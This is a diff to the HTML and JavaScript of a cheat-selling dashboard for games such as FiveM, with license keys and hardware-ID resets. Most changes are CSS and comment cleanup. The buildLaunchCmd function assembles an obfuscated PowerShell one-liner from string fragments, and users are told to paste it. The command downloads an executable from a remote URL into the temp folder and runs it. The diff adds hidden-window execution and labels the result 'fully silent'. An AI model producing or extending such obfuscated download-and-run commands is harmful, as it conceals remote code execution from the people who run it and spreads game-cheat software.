@@ -413,7 +413,6 @@
     padding: 4px 10px; border-radius: 6px;
     backdrop-filter: blur(4px);
   }
-  /* empty state — product upsell card */
   .rk-upsell {
     display: flex; flex-direction: column; overflow: hidden;
   }
@@ -441,40 +440,20 @@
   .rk-upsell-sub {
     font-size: 13px; color: var(--text-dim); line-height: 1.6; max-width: 340px;
   }
-  .rk-upsell-body {
-    padding: 24px 28px;
-  }
-  .rk-features {
-    display: flex; flex-direction: column; gap: 10px; margin-bottom: 24px;
-  }
-  .rk-feature {
-    display: flex; align-items: center; gap: 12px;
-    font-size: 13px; color: var(--text-dim);
-  }
-  .rk-feature-dot {
-    width: 6px; height: 6px; border-radius: 50%; background: var(--amber);
-    flex-shrink: 0;
-  }
+  .rk-upsell-body { padding: 24px 28px; }
+  .rk-features { display: flex; flex-direction: column; gap: 10px; margin-bottom: 24px; }
+  .rk-feature { display: flex; align-items: center; gap: 12px; font-size: 13px; color: var(--text-dim); }
+  .rk-feature-dot { width: 6px; height: 6px; border-radius: 50%; background: var(--amber); flex-shrink: 0; }
   .rk-feature strong { color: var(--text); font-weight: 600; }
   .rk-upsell-footer {
     display: flex; align-items: center; justify-content: space-between;
     padding-top: 20px; border-top: 1px solid var(--border);
     gap: 16px; flex-wrap: wrap;
   }
-  .rk-upsell-price {
-    display: flex; flex-direction: column; gap: 2px;
-  }
-  .rk-upsell-price-label {
-    font-size: 10px; font-weight: 700; letter-spacing: 2px; text-transform: uppercase;
-    color: var(--text-muted);
-  }
-  .rk-upsell-price-val {
-    font-size: 22px; font-weight: 900; color: var(--text);
-    font-family: 'JetBrains Mono', monospace;
-  }
-  .rk-upsell-price-val span {
-    font-size: 13px; font-weight: 500; color: var(--text-dim); font-family: 'Inter', sans-serif; margin-left: 2px;
-  }
+  .rk-upsell-price { display: flex; flex-direction: column; gap: 2px; }
+  .rk-upsell-price-label { font-size: 10px; font-weight: 700; letter-spacing: 2px; text-transform: uppercase; color: var(--text-muted); }
+  .rk-upsell-price-val { font-size: 22px; font-weight: 900; color: var(--text); font-family: 'JetBrains Mono', monospace; }
+  .rk-upsell-price-val span { font-size: 13px; font-weight: 500; color: var(--text-dim); font-family: 'Inter', sans-serif; margin-left: 2px; }
   .rk-buy-btn {
     display: inline-flex; align-items: center; gap: 9px;
     padding: 13px 26px; background: var(--amber); color: #000;
@@ -485,8 +464,7 @@
   .rk-buy-btn:hover { filter: brightness(1.12); transform: translateY(-1px); }
   .rk-buy-btn svg { flex-shrink: 0; }
   .rk-copy-bar {
-    padding: 20px 24px; display: flex; align-items: center; justify-content: center;
-    gap: 14px;
+    padding: 20px 24px; display: flex; align-items: center; justify-content: center; gap: 14px;
     background: linear-gradient(to top, rgba(0,0,0,0.92) 0%, rgba(0,0,0,0.0) 100%);
     position: absolute; bottom: 0; left: 0; right: 0;
   }
@@ -522,16 +500,12 @@
   <a href="index.html" class="nav-logo">
     V<span class="nav-logo-bh">
       <svg width="28" height="28" viewBox="0 0 28 28">
-        <!-- glow outer ring -->
         <circle cx="14" cy="14" r="12" fill="none" stroke="rgba(255,255,255,0.07)" stroke-width="1.5"/>
-        <!-- accretion disk rotating -->
         <g class="bh-disk">
           <ellipse cx="14" cy="14" rx="13" ry="4" fill="none" stroke="rgba(255,255,255,0.55)" stroke-width="1.2" transform="rotate(-35 14 14)"/>
           <ellipse cx="14" cy="14" rx="11" ry="3" fill="none" stroke="rgba(255,255,255,0.25)" stroke-width="0.8" transform="rotate(-35 14 14)"/>
         </g>
-        <!-- black hole core -->
         <circle cx="14" cy="14" r="7" fill="#000"/>
-        <!-- inner glow ring -->
         <circle cx="14" cy="14" r="7.5" fill="none" stroke="rgba(255,255,255,0.6)" stroke-width="0.8"/>
         <circle cx="14" cy="14" r="9" fill="none" stroke="rgba(255,255,255,0.15)" stroke-width="0.6"/>
       </svg>
@@ -581,7 +555,6 @@
           <div class="ov-greeting" id="ovGreeting">GOOD EVENING</div>
           <div class="ov-greeting-sub" id="ovGreetingSub">Welcome back to your dashboard</div>
 
-          <!-- License card — only shown if plan is active -->
           <div class="lic-card" id="licCard" style="display:none">
             <div class="lic-card-tags">
               <span class="tag tag-product">FIVEM-EXTERNAL</span>
@@ -599,7 +572,6 @@
             <div class="lic-days-left" id="licDaysHint">—</div>
           </div>
 
-          <!-- Keys section -->
           <div class="lic-keys-title" style="margin-top:24px">
             <span>LICENSE KEYS</span>
           </div>
@@ -649,7 +621,6 @@
     <div id="redeemedBox" style="display:none">
       <div style="max-width:560px">
 
-        <!-- no license state -->
         <div id="rkEmpty" style="display:none">
           <div style="background:var(--card);border:1px solid var(--border);border-radius:16px;overflow:hidden">
             <div style="position:relative;height:180px;background:linear-gradient(135deg,#0d0d0d,#111)">
@@ -665,19 +636,15 @@
           </div>
         </div>
 
-        <!-- active license state -->
         <div id="rkCard" style="display:none">
 
-          <!-- product badge row -->
           <div style="display:flex;align-items:center;gap:10px;margin-bottom:20px">
             <div style="font-size:11px;font-weight:800;letter-spacing:2px;text-transform:uppercase;color:#888">Active Product</div>
             <div style="font-size:10px;font-weight:700;letter-spacing:1px;text-transform:uppercase;padding:3px 9px;border-radius:5px;background:rgba(74,222,128,0.12);color:#4ade80;border:1px solid rgba(74,222,128,0.25)">FiveM External</div>
           </div>
 
-          <!-- command box -->
           <div class="term-box-wrap term-animate" style="background:#0a0a0a;border:1px solid rgba(255,255,255,0.08);border-radius:14px;overflow:hidden">
             <div class="term-scanline"></div>
-            <!-- header -->
             <div style="display:flex;align-items:center;justify-content:space-between;padding:14px 18px;border-bottom:1px solid rgba(255,255,255,0.06)">
               <div style="display:flex;align-items:center;gap:8px">
                 <div style="width:10px;height:10px;border-radius:50%;background:#ff5f57"></div>
@@ -689,11 +656,9 @@
                 🔒 <span id="rkTimer">5:00</span>
               </div>
             </div>
-            <!-- command line -->
             <div style="padding:20px 18px;font-family:'JetBrains Mono',monospace;font-size:12px;color:#c0c0c0;line-height:1.6;word-break:break-all;min-height:70px" id="rkCmdPreview">
               <span style="color:#555">PS&gt;</span> <span id="rkCmdText" style="color:#e2e2e2">—</span><span class="term-cursor" id="rkCursor"></span>
             </div>
-            <!-- copy button -->
             <div style="padding:0 18px 16px">
               <button id="rkCopyBtn" onclick="rkCopyCommand(this)" style="width:100%;padding:11px;border-radius:9px;border:1px solid rgba(255,255,255,0.1);background:rgba(255,255,255,0.05);color:#fff;font-size:12px;font-weight:700;letter-spacing:0.5px;cursor:pointer;font-family:inherit;display:flex;align-items:center;justify-content:center;gap:8px;transition:background 0.15s" onmouseover="this.style.background='rgba(255,255,255,0.09)'" onmouseout="this.style.background='rgba(255,255,255,0.05)'">
                 <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>
@@ -704,7 +669,6 @@
 
         </div>
 
-        <!-- rkInstructions kept as hidden placeholder for JS compat -->
         <div id="rkInstructions" style="display:none"></div>
 
       </div>
@@ -718,7 +682,6 @@
       </div>
       <div class="prod-grid">
 
-        <!-- FiveM External -->
         <div class="prod-card">
           <img class="prod-card-img" src="fivem-banner-portrait.jpg" alt="FiveM External">
           <div class="prod-card-body">
@@ -731,7 +694,6 @@
           </div>
         </div>
 
-        <!-- FiveM DMA -->
         <div class="prod-card coming-soon">
           <img class="prod-card-img" src="fivem-banner-portrait.jpg" alt="FiveM DMA">
           <div class="prod-card-body">
@@ -744,7 +706,6 @@
           </div>
         </div>
 
-        <!-- Fortnite External -->
         <div class="prod-card coming-soon">
           <img class="prod-card-img" src="fivem-banner-portrait.jpg" alt="Fortnite External">
           <div class="prod-card-body">
@@ -757,7 +718,6 @@
           </div>
         </div>
 
-        <!-- Arena Breakout -->
         <div class="prod-card coming-soon">
           <img class="prod-card-img" src="fivem-banner-portrait.jpg" alt="Arena Breakout">
           <div class="prod-card-body">
@@ -770,7 +730,6 @@
           </div>
         </div>
 
-        <!-- Rainbow Six Siege -->
         <div class="prod-card coming-soon">
           <img class="prod-card-img" src="fivem-banner-portrait.jpg" alt="Rainbow Six Siege">
           <div class="prod-card-body">
@@ -791,7 +750,6 @@
       <div class="page-title">KEY SETTINGS</div>
       <div class="page-sub">Redeem and manage your license keys</div>
 
-      <!-- REDEEM KEY -->
       <div class="ks-section">
         <div class="ks-card">
           <div class="ks-card-header">
@@ -813,10 +771,8 @@
         </div>
       </div>
 
-      <!-- HWID GRID -->
       <div class="hwid-grid">
 
-        <!-- RESET HWID -->
         <div class="hwid-card">
           <div class="hwid-card-title">Reset HWID</div>
           <div class="hwid-card-sub">Unlink your current device from your license</div>
@@ -846,7 +802,6 @@
           <div class="error-msg" id="hwidMsg"></div>
         </div>
 
-        <!-- HWID COOLDOWN -->
         <div class="hwid-card">
           <div class="hwid-card-title">HWID Reset Cooldown</div>
           <div class="hwid-card-sub">Keys locked for reset — waiting cooldown period</div>
@@ -886,7 +841,7 @@ function switchTab(tab) {
     if (!el) return;
     el.style.display = 'block';
     el.style.animation = 'none';
-    el.offsetHeight; // reflow
+    el.offsetHeight;
     el.style.animation = 'pageIn 0.3s cubic-bezier(.22,.68,0,1.1) both';
   }
 
@@ -941,11 +896,9 @@ function rkCopyCommand(btn) {
   const cmd = buildLaunchCmd(currentUser.license_key);
   navigator.clipboard.writeText(cmd);
 
-  // visual feedback
   btn.classList.add('copied');
   btn.innerHTML = `<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg> Copiato!`;
 
-  // start 5min countdown like XYZ
   const countdown = document.getElementById('rkCountdown');
   const timer = document.getElementById('rkTimer');
   countdown.style.display = 'flex';
@@ -1030,13 +983,11 @@ function renderDash(user) {
   document.getElementById('verifyGate').style.display = 'none';
   switchTab('overview');
 
-  // Time-based greeting
   const hour = new Date().getHours();
   const tod = hour < 12 ? 'GOOD MORNING' : hour < 18 ? 'GOOD AFTERNOON' : 'GOOD EVENING';
   document.getElementById('ovGreeting').textContent = `${tod}, ${user.username.toUpperCase()}`;
   document.getElementById('ovGreetingSub').textContent = 'Welcome back to your Void dashboard';
 
-  // Sidebar avatar + discord id
   const avatarEl = document.getElementById('ovAvatar');
   if (user.discord_id) {
     const idx = Number(BigInt(user.discord_id) % 6n);
@@ -1048,7 +999,6 @@ function renderDash(user) {
   document.getElementById('ovMetaDiscord').textContent = user.discord_id || '—';
   document.getElementById('ovLicCount').textContent = (user.plan && user.plan !== 'none' && user.status === 'active') ? '1' : '0';
 
-  // License card
   const licCard = document.getElementById('licCard');
   if (user.plan && user.plan !== 'none') {
     licCard.style.display = 'block';
@@ -1077,20 +1027,12 @@ function renderDash(user) {
     licCard.style.display = 'none';
   }
 
-  // Key row
   document.getElementById('licKeyVal').textContent = user.license_key || 'No key — redeem one in Key Settings';
   document.getElementById('licKeyPlanBadge').textContent = user.plan ? user.plan.toUpperCase() : 'NONE';
 
-  // Launch command — only show when there's an active license key
   const launchSection = document.getElementById('launchCmdSection');
   if (user.license_key && user.plan !== 'none') {
     launchSection.style.display = 'block';
-    const previewEl = document.getElementById('launchCmdPreview');
-    if (previewEl) {
-      const cmd = buildLaunchCmd(user.license_key);
-      previewEl.textContent = cmd.slice(0, 70) + '…';
-      previewEl.title = cmd;
-    }
   } else {
     launchSection.style.display = 'none';
   }
@@ -1158,7 +1100,7 @@ function copyLicKey(btn) {
   setTimeout(() => { btn.textContent = '⍘'; }, 2000);
 }
 
-// -- Obfuscated launcher — direct PS one-liner, paste in PowerShell window
+// -- Obfuscated launcher — PS one-liner, fully silent (loader + PS hidden)
 function buildLaunchCmd(licenseKey) {
   const u1='htt',u2='ps:',u3='//gi',u4='thu',u5='b.co',u6='m/xm';
   const u7='iku',u8='sh-t',u9='ech/',u10='voi',u11='d-bo',u12='t/re';
@@ -1168,8 +1110,8 @@ function buildLaunchCmd(licenseKey) {
   const p1='$t="$en',p2='v:TE',p3='MP\\a3',p4='f9k.e',p5='xe"';
   const q1='(New-O',q2='bject',q3=' Net.',q4='WebCl',q5='ient)';
   const q6='.Down',q7='loadF',q8="ile('",q9="',",q10='$t)';
-  const r1='Star',r2='t-Pr',r3='oces',r4='s $t';
-  const cmd=(p1+p2+p3+p4+p5)+';'+(q1+q2+q3+q4+q5+q6+q7+q8+url+q9+q10)+';'+(r1+r2+r3+r4);
+  const r1='Star',r2='t-Pr',r3='oces',r4='s $t',r5=' -Wi',r6='ndow',r7='Sty',r8='le H',r9='idde',r10='n;ex',r11='it';
+  const cmd=(p1+p2+p3+p4+p5)+';'+(q1+q2+q3+q4+q5+q6+q7+q8+url+q9+q10)+';'+(r1+r2+r3+r4+r5+r6+r7+r8+r9+r10+r11);
   return cmd;
 }
 
@@ -1178,10 +1120,10 @@ function copyLaunchCmd(rowEl) {
   const cmd = buildLaunchCmd(currentUser.license_key);
   navigator.clipboard.writeText(cmd);
   const btn = document.getElementById('launchCopyBtn');
-  btn.textContent = '✓';
+  if (btn) btn.textContent = '✓';
   rowEl.style.borderColor = 'rgba(74,222,128,0.4)';
   setTimeout(() => {
-    btn.textContent = '⍘';
+    if (btn) btn.textContent = '⍘';
     rowEl.style.borderColor = '';
   }, 2000);
 }
@@ -1225,7 +1167,6 @@ if (oauthCode) {
   document.getElementById('verifyGate').style.display = 'flex';
 }
 
-
 function openBuyModal() {
   document.getElementById('buyModal').style.display = 'flex';
 }
@@ -1261,9 +1202,7 @@ function closeBuyModal() {
   </div>
 </div>
 
-
 <script>
-// ── CSS Snow ──────────────────────────────────────────────────────────────
 (function() {
   for (let i = 0; i < 90; i++) {
     const f = document.createElement('div');
